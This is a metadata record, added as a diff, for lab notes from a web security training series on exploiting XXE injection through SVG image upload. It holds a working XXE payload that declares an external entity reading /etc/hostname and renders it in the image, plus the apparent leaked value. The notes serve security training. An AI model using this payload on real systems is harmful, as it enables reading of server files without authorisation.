@@ -1,0 +1,27 @@
+id: wsa/xxe-injection/lab-08/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-08/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-08/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 59ebfa87da131fb94784e4901f258746aaeb61e01d5a629d914cfe8c520c7183
+ingest_hash: 59ebfa87da131fb94784e4901f258746aaeb61e01d5a629d914cfe8c520c7183
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab 8 - Exploiting XXE via image file upload
+
+  Target Goal - Exploit XXE injection in the file upload functionality to display the content of the /etc/hostname file.
+
+  Analysis:
+
+  <?xml version="1.0" standalone="yes"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1"><text font-size="16" x="0" y="16">&xxe;</text></svg>
+
+  f466152c1a55
